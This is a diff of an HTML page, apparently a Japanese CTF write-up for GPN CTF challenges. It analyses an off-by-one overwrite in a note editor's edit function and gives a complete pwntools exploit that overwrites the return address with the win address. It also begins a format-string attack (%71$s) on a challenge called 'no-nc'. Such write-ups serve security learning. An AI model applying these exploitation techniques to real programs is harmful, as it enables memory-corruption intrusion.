+<span class="giallo-l"><span class="z-24">    for</span><span class="z-18"> (</span><span class="z-24">int</span><span class="z-18"> i </span><span class="z-15">=</span><span class="z-33"> 0</span><span class="z-15">;</span><span class="z-18"> i </span><span class="z-24">&lt;</span><span class="z-18"> size </span><span class="z-15">-</span><span class="z-33">1</span><span class="z-15">;</span><span class="z-18"> i</span><span class="z-15">++</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-24">        int</span><span class="z-18"> c </span><span class="z-15">=</span><span class="z-13"> getc</span><span class="z-18">(</span><span class="z-13">stream</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        if</span><span class="z-18"> (c </span><span class="z-24">==</span><span class="z-18"> EOF)</span><span class="z-24"> break</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-15">        *</span><span class="z-18">(cursor</span><span class="z-15">++</span><span class="z-18">)</span><span class="z-15"> =</span><span class="z-18"> c</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        if</span><span class="z-18"> (c </span><span class="z-24">==</span><span class="z-15"> &#39;\n&#39;</span><span class="z-18">)</span><span class="z-24"> break</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">    }</span></span>
+<span class="giallo-l"><span class="z-5 z-i">    // *cursor = &#39;\0&#39;; // our note is always null terminated</span></span>
+<span class="giallo-l"><span class="z-24">    return</span><span class="z-18"> s</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p><code>edit</code>は以下。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span style="color: #BB9AF7;">void</span><span style="color: #7AA2F7;"> edit</span><span style="color: #9ABDF5;">(</span><span>Note</span><span style="color: #89DDFF;">*</span><span style="color: #E0AF68;"> note</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Give me an offset where you want to start editing: </span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    uint32_t</span><span style="color: #9ABDF5;"> offset</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    SCANLINE</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #C0CAF5;">%u</span><span style="color: #89DDFF;">&quot;, &amp;</span><span style="color: #7AA2F7;">offset</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">How many bytes do you want to overwrite: </span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    int64_t</span><span style="color: #9ABDF5;"> length</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">    SCANLINE</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #C0CAF5;">%ld</span><span style="color: #89DDFF;">&quot;, &amp;</span><span style="color: #7AA2F7;">length</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    if</span><span style="color: #9ABDF5;"> (offset </span><span style="color: #BB9AF7;">&lt;=</span><span style="color: #C0CAF5;"> note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">pos</span><span style="color: #9ABDF5;">) {</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        uint32_t</span><span style="color: #9ABDF5;"> lookback </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> (</span><span style="color: #C0CAF5;">note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">pos</span><span style="color: #89DDFF;"> -</span><span style="color: #9ABDF5;"> offset)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        if</span><span style="color: #9ABDF5;"> (length </span><span style="color: #BB9AF7;">&lt;=</span><span style="color: #C0CAF5;"> note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">budget</span><span style="color: #89DDFF;"> +</span><span style="color: #9ABDF5;"> lookback) {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">            fgets</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">buffer</span><span style="color: #89DDFF;"> +</span><span style="color: #7AA2F7;"> offset</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;"> length </span><span style="color: #89DDFF;">+</span><span style="color: #FF9E64;"> 2</span><span style="color: #89DDFF;">,</span><span style="color: #7AA2F7;"> stdin</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span><span style="color: #51597D;font-style: italic;"> // plus newline and null byte</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            uint32_t</span><span style="color: #9ABDF5;"> written </span><span style="color: #89DDFF;">=</span><span style="color: #7AA2F7;"> strcspn</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">buffer</span><span style="color: #89DDFF;"> +</span><span style="color: #7AA2F7;"> offset</span><span style="color: #89DDFF;">, &quot;\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;"> +</span><span style="color: #FF9E64;"> 1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            if</span><span style="color: #9ABDF5;"> (written </span><span style="color: #BB9AF7;">&gt;</span><span style="color: #9ABDF5;"> lookback) {</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">                note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">budget</span><span style="color: #89DDFF;"> -=</span><span style="color: #9ABDF5;"> written </span><span style="color: #89DDFF;">-</span><span style="color: #9ABDF5;"> lookback</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">                note</span><span style="color: #89DDFF;">-&gt;</span><span style="color: #C0CAF5;">pos</span><span style="color: #89DDFF;"> +=</span><span style="color: #9ABDF5;"> written </span><span style="color: #89DDFF;">-</span><span style="color: #9ABDF5;"> lookback</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">            }</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">        }</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    }</span><span style="color: #BB9AF7;"> else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">        printf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">Maybe write something there first.</span><span style="color: #89DDFF;">\n&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    }</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span class="z-24">void</span><span class="z-13"> edit</span><span class="z-18">(</span><span>Note</span><span class="z-15">*</span><span class="z-29"> note</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-13">    printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Give me an offset where you want to start editing: </span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    uint32_t</span><span class="z-18"> offset</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">    SCANLINE</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-25">%u</span><span class="z-15">&quot;, &amp;</span><span class="z-13">offset</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">    printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">How many bytes do you want to overwrite: </span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    int64_t</span><span class="z-18"> length</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">    SCANLINE</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-25">%ld</span><span class="z-15">&quot;, &amp;</span><span class="z-13">length</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">    if</span><span class="z-18"> (offset </span><span class="z-24">&lt;=</span><span class="z-25"> note</span><span class="z-15">-&gt;</span><span class="z-25">pos</span><span class="z-18">) {</span></span>
+<span class="giallo-l"><span class="z-24">        uint32_t</span><span class="z-18"> lookback </span><span class="z-15">=</span><span class="z-18"> (</span><span class="z-25">note</span><span class="z-15">-&gt;</span><span class="z-25">pos</span><span class="z-15"> -</span><span class="z-18"> offset)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">        if</span><span class="z-18"> (length </span><span class="z-24">&lt;=</span><span class="z-25"> note</span><span class="z-15">-&gt;</span><span class="z-25">budget</span><span class="z-15"> +</span><span class="z-18"> lookback) {</span></span>
+<span class="giallo-l"><span class="z-13">            fgets</span><span class="z-18">(</span><span class="z-25">note</span><span class="z-15">-&gt;</span><span class="z-25">buffer</span><span class="z-15"> +</span><span class="z-13"> offset</span><span class="z-15">,</span><span class="z-13"> length </span><span class="z-15">+</span><span class="z-33"> 2</span><span class="z-15">,</span><span class="z-13"> stdin</span><span class="z-18">)</span><span class="z-15">;</span><span class="z-5 z-i"> // plus newline and null byte</span></span>
+<span class="giallo-l"><span class="z-24">            uint32_t</span><span class="z-18"> written </span><span class="z-15">=</span><span class="z-13"> strcspn</span><span class="z-18">(</span><span class="z-25">note</span><span class="z-15">-&gt;</span><span class="z-25">buffer</span><span class="z-15"> +</span><span class="z-13"> offset</span><span class="z-15">, &quot;\n&quot;</span><span class="z-18">)</span><span class="z-15"> +</span><span class="z-33"> 1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24">            if</span><span class="z-18"> (written </span><span class="z-24">&gt;</span><span class="z-18"> lookback) {</span></span>
+<span class="giallo-l"><span class="z-25">                note</span><span class="z-15">-&gt;</span><span class="z-25">budget</span><span class="z-15"> -=</span><span class="z-18"> written </span><span class="z-15">-</span><span class="z-18"> lookback</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-25">                note</span><span class="z-15">-&gt;</span><span class="z-25">pos</span><span class="z-15"> +=</span><span class="z-18"> written </span><span class="z-15">-</span><span class="z-18"> lookback</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">            }</span></span>
+<span class="giallo-l"><span class="z-18">        }</span></span>
+<span class="giallo-l"><span class="z-18">    }</span><span class="z-24"> else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-13">        printf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">Maybe write something there first.</span><span class="z-15">\n&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">    }</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p><code>offset</code>は<code>pos</code>以下でなければならない。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span> hello, world!\n_______</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span> hello, world!\n_______</span></span>
 <span class="giallo-l"><span>|                |</span></span>
 <span class="giallo-l"><span>+----------------+</span></span>
 <span class="giallo-l"><span> ここまで</span></span></code></pre>
 <p><code>lookback</code>は<code>pos-offset</code>となる。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>もしoffset=5だとしたら</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>もしoffset=5だとしたら</span></span>
 <span class="giallo-l"><span>                pos 14</span></span>
 <span class="giallo-l"><span>                |</span></span>
 <span class="giallo-l"><span> hello, world!\n_______</span></span>
@@ -319,7 +343,7 @@ strcspnは改行を探し、それまでの文字数+1の数を書き込んだ�
 <span class="giallo-l"><span>lookback = 9</span></span></code></pre>
 <p><code>length</code>は<code>budget+lookback</code>以下でなければならない。<br />
 <code>budget</code>を超えないように、現在の<code>pos</code>の位置からoffsetがどれほど前に行くのかによって、渡された<code>length</code>を判定している。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>budget = 1024-14 = 1010</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>budget = 1024-14 = 1010</span></span>
 <span class="giallo-l"><span>length &lt;= budget + lookback = 1019 = true</span></span></code></pre>
 <p>それと、NULLbyteがついているから<code>length+2</code>だみたいなことを言っているが、NULLはどこで付与されているのだろうか。<code>fgets</code>にも付与されてはいなかった。<br />
 2で読み出す際、<code>puts</code>で読み出しており、NULLがあるなら止まるはずである。スタックを確認したが、ナルはなかった。<br />
@@ -340,117 +364,138 @@ strcspnは改行を探し、それまでの文字数+1の数を書き込んだ�
 こうなると<code>offset</code>は確かに<code>buffer</code>の中央程度を指していることになり、そこから半分上書きしたとて、「開始位置をずらした<code>buffer</code>の限界(1024)」を超えることは難しいが、「本来のレイアウトにおける<code>buffer</code>の限界」は超えることが可能になる。<br />
 そして、本来のレイアウトの先にはリターンアドレスがあるため、これを上書きすることが、本来の<code>buffer</code>の下位1byteの値によっては可能になるというアイデア。<br />
 なのでもちろん2回目の<code>edit</code>は<code>win</code>のアドレスを敷き詰めている。また、下位を<code>ff</code>にずらしている以上、8byteにアラインされていないため、1byte余分に敷き詰めるか<code>offset</code>を7byte下げるかのどちらかをしないと、<code>win</code>のアドレスが整列しないため、<code>offset</code>は505バイトにして、<code>length</code>を512バイト(アドレス64個分)に設定しておいた。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">./chall</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> process</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">./chall</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">#p = remote(&quot;ironshire-of-mega-ultra-industry.gpn23.ctf.kitctf.de&quot;, &quot;443&quot;, ssl=True)</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">./chall</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> process</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">./chall</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i">#p = remote(&quot;ironshire-of-mega-ultra-industry.gpn23.ctf.kitctf.de&quot;, &quot;443&quot;, ssl=True)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">6. Quit</span><span style="color: #89DDFF;">\n&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">4</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">:</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">0</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">:</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">1024</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">1024</span><span style="color: #89DDFF;"> +</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;\xff&#39;</span><span> </span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">send</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">6. Quit</span><span class="z-15">\n&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">4</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">:</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">0</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">:</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">1024</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span class="z-24"> b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">1024</span><span class="z-15"> +</span><span class="z-24"> b</span><span class="z-15">&#39;\xff&#39;</span><span> </span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">send</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">6. Quit</span><span style="color: #89DDFF;">\n&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">4</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">:</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">505</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">:</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">512</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> p64</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">win</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">])</span><span style="color: #89DDFF;"> *</span><span style="color: #FF9E64;"> 64</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">6. Quit</span><span class="z-15">\n&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">4</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">:</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">505</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">:</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">512</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span class="z-13"> p64</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-25">sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">win</span><span class="z-15">&#39;</span><span class="z-18">])</span><span class="z-15"> *</span><span class="z-33"> 64</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">6. Quit</span><span style="color: #89DDFF;">\n&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">6</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">6. Quit</span><span class="z-15">\n&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">6</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">interactive</span><span style="color: #9ABDF5;">()</span></span></code></pre>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">interactive</span><span class="z-18">()</span></span></code></pre>
 <p><code>GPNCTF{NOW_yOU_5uRE1Y_ARE_RE4dY_7O_PWn_LaDybIRD!}</code></p>
 <h2 id="no-nc">no-nc</h2>
 <p>入力に<code>. / n c</code>が入っていると入力を受け付けない。<br />
 どうやらファイル自体にフラグがあり、また実行バイナリは<code>/nc</code>にあるらしい。<br />
 また、Dockerfileに<code>RUN gcc nc.c -o /nc -DRAW_FLAG="$FLAG"</code>という記述があり、<code>-DRAW_FLAG="$FLAG"</code>は<code>$FLAG</code>環境変数にある文字列を<code>RAW_FLAG</code>に注入している。<br />
 これコマンドライン引数だから、これを持っているメモリ領域を見たらフラグが見えるのでは？</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>snprintf(filename, (sizeof filename)-1, buf);</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>snprintf(filename, (sizeof filename)-1, buf);</span></span>
 <span class="giallo-l"><span>本来bufの箇所は &quot;%s&quot;, buf のように書かれるはずだが、bufだけになっているので書式文字列の脆弱性がある。</span></span>
 <span class="giallo-l"><span>bufの箇所で指定された文字列(本来は書式文字列)が、(sizeof filename)-1だけfilenameに書き込まれる</span></span></code></pre>
 <p>というか<code>sizeof filename</code>はどう考えても8byteになってしまっており、1引いているので、7byteしか書き込めないことが分かる。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>calloc(200, 1);</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>calloc(200, 1);</span></span>
 <span class="giallo-l"><span>ヒープに1byteの配列が200個作成</span></span></code></pre>
 <p>結局、書式文字列をブルートフォースしたら、なぜかバイナリファイル自体が読めてしまった。<br />
 どうやら<code>%71$s</code>で<code>./nc</code>という文字を読んだらしい。<br />
 これがそのまま<code>open("%71$s", 0)</code>に渡され、<code>open</code>がこれを<code>./nc</code>に展開し、実行バイナリをそのまま読み込んだため、バイナリにハードコードされているフラグが読めたということになる。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
 <span class="giallo-l"></span>
